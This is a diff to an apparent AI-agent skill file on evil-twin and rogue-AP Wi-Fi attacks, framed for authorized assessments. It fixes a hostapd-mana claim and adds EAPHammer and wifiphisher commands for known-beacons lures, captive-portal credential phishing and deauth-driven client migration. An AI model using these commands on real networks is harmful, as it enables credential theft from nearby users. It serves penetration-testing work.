@@ -1,7 +1,7 @@
 ---
 name: godmode-evil-twin
 description: "Rogue-AP and evil-twin attacks for authorized wireless assessments: stand up a look-alike AP (hostapd/hostapd-mana/eaphammer/wifiphisher), run KARMA and MANA to answer clients' probe requests, use the Known Beacons attack to broadcast a dictionary of likely SSIDs, drive deauth-assisted client migration from the real AP to yours, and harvest credentials via captive portals or upstream MITM. Covers open/OWE network cloning, PSK-handshake and WPA3 transition downgrade capture, PMF constraints, and karma/mana selective probe responses. Load for rogue AP, evil twin, captive-portal phishing, KARMA/MANA, or forcing clients onto your AP."
-version: "1.1.0"
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: wireless
 surface: "Wi-Fi clients / rogue access point"
@@ -79,6 +79,12 @@ sources:
   - title: "HackTricks — Pentesting Wifi (Evil Twin / KARMA)"
     url: "https://book.hacktricks.xyz/generic-methodologies-and-resources/pentesting-wifi"
     kind: research
+  - title: "hostapd-mana sample config (MANA options)"
+    url: "https://github.com/sensepost/hostapd-mana/blob/master/hostapd/hostapd.conf"
+    kind: tool
+  - title: "EAPHammer CLI (--known-beacons, --known-ssids-file)"
+    url: "https://github.com/s0lst1c3/eaphammer/blob/master/core/cli.py"
+    kind: tool
 ---
 
 # Evil Twin & Rogue AP — KARMA/MANA, Known Beacons, Captive Portals
@@ -155,13 +161,17 @@ sudo hostapd-mana mana.conf
 
 ## Attack 3 — Known Beacons (defeat non-probing clients)
 
-Instead of waiting for probes, **broadcast beacons for a dictionary of likely SSIDs** (common defaults, local businesses, "attwifi", "xfinitywifi", airport/hotel names). A client with any of those in its PNL sees "its" network and auto-joins. Wifiphisher pioneered this; hostapd-mana supports a Known Beacons list.
+Instead of waiting for probes, **broadcast beacons for a dictionary of likely SSIDs** (common defaults, local businesses, "attwifi", "xfinitywifi", airport/hotel names). A client with any of those in its PNL sees "its" network and auto-joins. Wifiphisher (`-kB`/`--known-beacons`) and EAPHammer (`--known-beacons`) implement it. hostapd-mana itself has **no** known-beacons option: its `mana_ssid_filter_file` is only an allow/deny list (with `mana_ssid_filter_type`) for which probed SSIDs MANA answers, not a list of SSIDs to beacon.
 
 ```bash
-# hostapd-mana known-beacons: supply a wordlist of SSIDs to beacon
-#   known_beacons=1
-#   mana_ssid_filter_file=/path/to/ssid-wordlist.txt
-# pulls auto-join clients even when they send no directed probes
+# EAPHammer: MANA + loud mode + persistent known beacons from an in-scope SSID list
+./eaphammer -i wlan0 --essid FreeWiFi --captive-portal --mana --loud \
+            --known-beacons --known-ssids-file inscope-ssids.txt     # check ./eaphammer -h on your build
+# Wifiphisher: built-in list of popular WLAN names
+sudo wifiphisher -aI wlan0 -kB -p firmware-upgrade
+# hostapd-mana: restrict which probed SSIDs MANA answers (scope control, not beaconing)
+#   mana_ssid_filter_file=/etc/hostapd-mana/inscope.txt
+#   mana_ssid_filter_type=1        # 1 = allow-list (default), 0 = deny-list
 ```
 
 Use a curated, in-scope SSID list — not an indiscriminate mega-dictionary (that's mass targeting and out of our scope).
@@ -238,7 +248,7 @@ Verify any CVE/version claim against vendor/NVD advisories before reporting.
 sudo hostapd rogue.conf & sudo dnsmasq -C dnsmasq.conf   # + portal
 # B) KARMA/MANA (catch probing clients)
 sudo hostapd-mana mana.conf          # enable_mana=1, mana_loud=1, mana_wpaout=...
-# C) Known Beacons (catch non-probing clients) -> known_beacons=1 + SSID list
+# C) Known Beacons (catch non-probing clients): EAPHammer --known-beacons --known-ssids-file, or wifiphisher -kB
 # D) captive-portal phishing (full chain)
 sudo wifiphisher -aI wlan0 -eI wlan1 -p firmware-upgrade
 # E) migration (PMF off + authorized): targeted deauth
@@ -266,3 +276,5 @@ sudo aireplay-ng --deauth 5 -a <REAL_BSSID> -c <CLIENT> wlan0mon
 - eaphammer — https://github.com/s0lst1c3/eaphammer
 - Evil twin (wireless) — https://en.wikipedia.org/wiki/Evil_twin_(wireless_networks)
 - HackTricks — Pentesting Wifi — https://book.hacktricks.xyz/generic-methodologies-and-resources/pentesting-wifi
+- hostapd-mana sample config (MANA options) — https://github.com/sensepost/hostapd-mana/blob/master/hostapd/hostapd.conf
+- EAPHammer CLI (--known-beacons, --known-ssids-file) — https://github.com/s0lst1c3/eaphammer/blob/master/core/cli.py
